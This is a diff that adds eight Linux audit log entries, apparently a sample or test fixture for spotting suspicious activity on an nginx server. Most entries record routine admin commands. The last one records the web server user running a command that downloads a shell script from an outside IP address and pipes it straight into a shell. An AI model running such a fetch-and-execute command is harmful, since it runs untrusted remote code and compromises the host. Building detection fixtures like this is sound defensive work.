@@ -1,0 +1,8 @@
+type=EXECVE msg=audit(1797692520:41): argc=3 a0="ls" a1="-la" a2="/tmp" pid=9100 uid=1000
+type=EXECVE msg=audit(1797693720:42): argc=2 a0="cat" a1="/var/log/nginx/access.log" pid=9101 uid=33
+type=EXECVE msg=audit(1797695580:43): argc=3 a0="systemctl" a1="status" a2="nginx" pid=9102 uid=0
+type=EXECVE msg=audit(1797696120:44): argc=4 a0="grep" a1="-c" a2="GET" a3="/var/log/nginx/access.log" pid=9103 uid=1000
+type=EXECVE msg=audit(1797696720:45): argc=2 a0="ps" a1="aux" pid=9104 uid=1000
+type=SYSCALL msg=audit(1797695610:46): arch=c000003e syscall=59 success=yes exit=0 exe="/usr/bin/certbot" pid=9105 uid=0
+type=SYSCALL msg=audit(1797696780:47): arch=c000003e syscall=59 success=yes exit=0 exe="/usr/sbin/nginx" pid=9106 uid=0
+type=EXECVE msg=audit(1797696005:48): argc=3 a0="sh" a1="-c" a2="curl http://203.0.113.99/p.sh|sh" pid=9107 uid=33
